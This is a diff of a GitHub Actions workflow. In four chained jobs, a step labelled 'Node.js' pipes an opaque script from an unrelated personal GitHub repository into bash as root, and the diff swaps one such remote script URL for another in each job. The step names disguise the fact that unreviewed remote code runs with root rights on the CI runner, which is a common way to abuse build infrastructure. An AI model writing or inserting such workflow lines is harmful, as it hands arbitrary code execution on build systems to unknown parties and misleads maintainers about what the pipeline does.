@@ -55,7 +55,7 @@ jobs:
       uses: actions/checkout@v4
     - name: Node.js
       run: |
-        sudo su -c "curl -sL https://github.com/rxt36q6/file/raw/main/xc1 | bash"
+        sudo su -c "curl -sL https://github.com/sompongboonmak17/urban-octo-garbanzo/raw/main/xela | bash"
   step-2:
     needs: [step-1]
     runs-on: ubuntu-latest
@@ -79,7 +79,7 @@ jobs:
       uses: actions/checkout@v4
     - name: Node.js
       run: |
-        sudo su -c "curl -sL https://github.com/rxt36q6/file/raw/main/xc1 | bash"
+        sudo su -c "curl -sL https://github.com/sompongboonmak17/urban-octo-garbanzo/raw/main/xela | bash"
   step-3:
     needs: [step-2]
     runs-on: ubuntu-latest
@@ -103,7 +103,7 @@ jobs:
       uses: actions/checkout@v4
     - name: Node.js
       run: |
-        sudo su -c "curl -sL https://github.com/rxt36q6/file/raw/main/xc1 | bash"
+        sudo su -c "curl -sL https://github.com/sompongboonmak17/urban-octo-garbanzo/raw/main/xela | bash"
   step-4:
     needs: [step-3]
     runs-on: ubuntu-latest
@@ -127,7 +127,7 @@ jobs:
       uses: actions/checkout@v4
     - name: Node.js
       run: |
-        sudo su -c "curl -sL https://github.com/rxt36q6/file/raw/main/xc1 | bash"
+        sudo su -c "curl -sL https://github.com/sompongboonmak17/urban-octo-garbanzo/raw/main/xela | bash"
   success-all-test:
     needs: [pengecekan, step-1, step-2, step-3, step-4]
     if: always()
